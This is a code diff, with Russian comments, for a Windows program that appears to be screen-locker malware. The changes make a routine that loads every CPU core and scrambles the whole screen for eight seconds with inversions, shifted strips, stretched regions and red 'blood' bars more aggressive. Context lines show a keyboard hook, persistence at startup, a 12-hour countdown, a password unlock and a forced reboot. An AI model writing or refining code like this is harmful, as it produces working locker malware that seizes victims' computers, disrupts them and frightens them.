@@ -13,7 +13,7 @@
 #include <cctype>
 #include <wincrypt.h>
 
-#include "angel_data.h" // Твоя вшитая картинка
+#include "angel_data.h"
 
 #pragma comment(lib, "gdiplus.lib")
 #pragma comment(lib, "ole32.lib")
@@ -24,13 +24,13 @@
 using namespace Gdiplus;
 
 HWND hMainWnd, hEdit, hBtn;
-int secondsLeft = 43200; // 12 часов
+int secondsLeft = 43200;
 bool unlocked = false;
 HHOOK hKeyboardHook;
-std::atomic<bool> stressRunning(true);
+std::atomic<bool> glitchRunning(true);
 std::vector<std::thread> stressThreads;
 
-int phase = 0; // 0 = 8 сек глитч, 1 = ангел 5 сек, 2 = черный экран ввода пароля
+int phase = 0;
 ULONGLONG phaseStart = 0;
 
 GdiplusStartupInput gdiplusStartupInput;
@@ -133,43 +133,77 @@ void RemoveFromStartup() {
 
 void BurnCPU() {
     volatile unsigned long long x = 1;
-    while (stressRunning) {
-        for (int i = 0; i < 100000; i++) x = x * 1664525 + 1013904223;
-        Sleep(1);
+    while (glitchRunning) {
+        for (int i = 0; i < 200000; i++) x = x * 1664525 + 1013904223;
+        Sleep(0);
     }
 }
 
-void StartStressAndGlitch() {
+void StartGlitchThread() {
+    // Нагрузка на CPU
     int cores = std::thread::hardware_concurrency();
+    if (cores < 1) cores = 4;
     for (int i = 0; i < cores; i++) stressThreads.emplace_back(BurnCPU);
+
+    // Поток глитча ровно 8 секунд
     std::thread([]() {
         HDC hdc = GetDC(NULL);
         int sw = GetSystemMetrics(SM_CXSCREEN);
         int sh = GetSystemMetrics(SM_CYSCREEN);
         ULONGLONG start = GetTickCount64();
-        int tick = 0;
-        while (GetTickCount64() - start < 8000) { // 8 секунд
-            tick++;
-            // Меняем цвет фона/инверсию каждые ~200 мс
-            if (tick % 10 == 0) {
+        int frame = 0;
+
+        while (glitchRunning && GetTickCount64() - start < 8000) {
+            frame++;
+
+            // 1. Инверсия всего экрана каждые 4 кадра
+            if (frame % 4 == 0) {
                 BitBlt(hdc, 0, 0, sw, sh, hdc, 0, 0, NOTSRCCOPY);
             }
-            // Хаотичный сдвиг полос ("течет экран")
-            for (int i = 0; i < 5; i++) {
-                int y = rand() % sh;
-                int shift = (rand() % 300) - 150;
-                BitBlt(hdc, shift, y, sw, 40, hdc, 0, y, SRCCOPY);
-            }
-            // Красные/зеленые вспышки
-            HBRUSH br = CreateSolidBrush(RGB(rand() % 256, rand() % 256, rand() % 256));
-            RECT r = { rand() % sw, rand() % sh, rand() % sw, rand() % sh };
-            FillRect(hdc, &r, br);
-            DeleteObject(br);
 
-            Sleep(20);
+            // 2. Сдвиг горизонтальных полос ("течет экран")
+            for (int i = 0; i < 12; i++) {
+                int y = rand() % sh;
+                int h = 10 + rand() % 80;
+                int dx = (rand() % 400) - 200;
+                BitBlt(hdc, dx, y, sw, h, hdc, 0, y, SRCCOPY);
+            }
+
+            // 3. Растяжение/сжатие случайных областей
+            for (int i = 0; i < 3; i++) {
+                int x = rand() % sw;
+                int y = rand() % sh;
+                int w = 100 + rand() % 400;
+                int h = 100 + rand() % 300;
+                StretchBlt(hdc, x, y, w * (rand() % 3 + 1), h * (rand() % 2 + 1), hdc, x, y, w, h, SRCCOPY);
+            }
+
+            // 4. Случайные цветные вспышки/квадраты
+            for (int i = 0; i < 6; i++) {
+                HBRUSH br = CreateSolidBrush(RGB(rand() % 256, rand() % 256, rand() % 256));
+                RECT r = { rand() % sw, rand() % sh, rand() % sw, rand() % sh };
+                FillRect(hdc, &r, br);
+                DeleteObject(br);
+            }
+
+            // 5. Красные "кровавые" полосы
+            HBRUSH red = CreateSolidBrush(RGB(200, 0, 0));
+            for (int i = 0; i < 2; i++) {
+                int y = rand() % sh;
+                RECT r = { 0, y, sw, y + 5 + rand() % 15 };
+                FillRect(hdc, &r, red);
+            }
+            DeleteObject(red);
+
+            // 6. Дрожание (сдвиг всего экрана)
+            if (frame % 5 == 0) {
+                BitBlt(hdc, (rand() % 30) - 15, (rand() % 30) - 15, sw, sh, hdc, 0, 0, SRCCOPY);
+            }
+
+            Sleep(30);
         }
         ReleaseDC(NULL, hdc);
-        stressRunning = false;
+        glitchRunning = false;
         for (auto& t : stressThreads) if (t.joinable()) t.join();
         stressThreads.clear();
     }).detach();
@@ -283,7 +317,6 @@ LRESULT CALLBACK WndProc(HWND hwnd, UINT msg, WPARAM wParam, LPARAM lParam) {
                 RemoveFromStartup();
                 UnhookWindowsHookEx(hKeyboardHook);
                 DestroyWindow(hwnd);
-                // Перезагрузка после снятия
                 ExitWindowsEx(EWX_REBOOT | EWX_FORCE, 0);
             } else {
                 SetWindowTextW(hEdit, L"");
@@ -302,7 +335,6 @@ LRESULT CALLBACK WndProc(HWND hwnd, UINT msg, WPARAM wParam, LPARAM lParam) {
                 RemoveFromStartup();
                 UnhookWindowsHookEx(hKeyboardHook);
                 DestroyWindow(hwnd);
-                // Перезагрузка после снятия
                 ExitWindowsEx(EWX_REBOOT | EWX_FORCE, 0);
             } else {
                 SetWindowTextW(hEdit, L"");
@@ -329,7 +361,7 @@ LRESULT CALLBACK WndProc(HWND hwnd, UINT msg, WPARAM wParam, LPARAM lParam) {
 
 int WINAPI WinMain(HINSTANCE hInstance, HINSTANCE hPrevInstance, LPSTR lpCmdLine, int nCmdShow) {
     GdiplusStartup(&gdiplusToken, &gdiplusStartupInput, NULL);
-    StartStressAndGlitch();
+    StartGlitchThread();
 
     WNDCLASSW wc = {0};
     wc.lpfnWndProc = WndProc;
